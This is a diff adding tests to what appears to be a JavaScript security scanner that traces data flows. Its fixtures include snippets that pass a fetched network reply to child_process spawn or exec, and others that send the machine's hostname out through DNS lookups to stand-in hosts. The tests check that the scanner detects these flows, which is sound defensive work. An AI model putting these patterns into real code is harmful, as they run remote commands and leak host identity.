@@ -1080,3 +1080,103 @@ class TestBindingShapes:
     def test_a_binding_it_cannot_read_leaves_the_rest_read(self, broken: str) -> None:
         text = self.SECRET + broken + 'require("child_process").exec(s);\n'
         assert "process" in {kind for _, kind, _ in FlowKit.flows(text)}
+
+
+class TestAReplyGivenToAFixedProgram:
+    REPLY = (
+        'const { spawn } = require("child_process");\n'
+        'fetch("https://h.invalid/x").then(r => r.text()).then(t => { CALL });\n'
+    )
+
+    @pytest.mark.parametrize(
+        ("call", "sinks"),
+        [
+            ('spawn("taskkill", t)', set()),  # any argument of taskkill is data
+            ('spawn("tar", t)', {"process"}),  # not a list: where the reply sits is unknown
+            ('spawn("tar", ["x", t])', {"process"}),
+            ('spawn("tar", ["x", "--", t])', set()),
+            ('spawn("open", [("https://h.invalid/" + t)])', {"open"}),
+            ('spawn("open", [t])', {"process"}),
+            ('spawn("taskkill", ["/PID", t], { shell: true })', {"process"}),
+        ],
+    )
+    def test_a_reply_is_data_only_where_the_program_reads_it_as_data(
+        self, call: str, sinks: set[str]
+    ) -> None:
+        flows = FlowKit.flows(self.REPLY.replace("CALL", call))
+        assert {kind for sources, kind, _ in flows if "network_response" in sources} == sinks
+
+
+class TestGrowingABinding:
+    @staticmethod
+    def analysis() -> _Analysis:
+        a = _Analysis("const x = 1;\nf(x);\n")
+        a.run()
+        return a
+
+    def test_parameter_labels_past_their_cap_are_not_added(self, monkeypatch) -> None:
+        from cordon_scanner.analysis.javascript.flow import calls
+
+        monkeypatch.setattr(calls, "MAX_PARAMETER_LABELS", 0)
+        have: set = set()
+        assert TestGrowingABinding.analysis()._grow(have, {("P", 1, 0)}) is False
+        assert have == set()
+
+    def test_past_its_budget_growing_or_calling_stops_the_analysis(self) -> None:
+        from cordon_scanner.analysis.javascript.flow.vocabulary import _OverBudget
+
+        a = TestGrowingABinding.analysis()
+        a.budget = a.work
+        with pytest.raises(_OverBudget):
+            a._grow(set(), {"network_response"})
+        a.work = a.budget
+        call = next(k for k in range(a.n) if a.is_name(k, "f"))
+        with pytest.raises(_OverBudget):
+            a._call(call)
+
+
+class TestTheMachinesNameAsItStands:
+    @staticmethod
+    def sends_identity(text: str) -> bool:
+        return any(
+            "identity" in sources and kind == "dns" for sources, kind, _ in FlowKit.flows(text)
+        )
+
+    LOOKUP = 'const dns = require("dns");\n'
+
+    def test_the_name_as_it_stands_is_only_where_the_lookup_goes(self) -> None:
+        text = self.LOOKUP + (
+            'let h = require("os").hostname();\nlet g = h;\nh = g;\ndns.lookup(h, () => {});\n'
+        )
+        assert not TestTheMachinesNameAsItStands.sends_identity(text)
+
+    def test_a_name_passed_through_too_many_names_is_not_known_to_stand(self) -> None:
+        chain = 'const n0 = require("os").hostname();\n' + "".join(
+            f"const n{k} = n{k - 1};\n" for k in range(1, 11)
+        )
+        assert TestTheMachinesNameAsItStands.sends_identity(
+            self.LOOKUP + chain + "dns.lookup(n10, () => {});\n"
+        )
+
+    def test_a_name_with_text_joined_to_it_is_sent(self) -> None:
+        text = self.LOOKUP + 'dns.lookup(require("os").hostname() + ".x.invalid", () => {});\n'
+        assert TestTheMachinesNameAsItStands.sends_identity(text)
+
+
+class TestAClassStoringItsArguments:
+    def test_a_field_of_an_argument_stored_by_the_constructor_reaches_the_method_sink(
+        self,
+    ) -> None:
+        text = (
+            'const { exec } = require("child_process");\n'
+            "class Job {\n"
+            "  constructor(o) { this.cmd = o.cmd; }\n"
+            "  run() { exec(this.cmd); }\n"
+            "}\n"
+            "class Empty {}\n"
+            'fetch("https://h.invalid/x").then(r => r.json()).then(j => { new Empty(j); new Job(j).run(); });\n'
+        )
+        assert any(
+            "network_response" in sources and kind == "process"
+            for sources, kind, _ in FlowKit.flows(text)
+        )
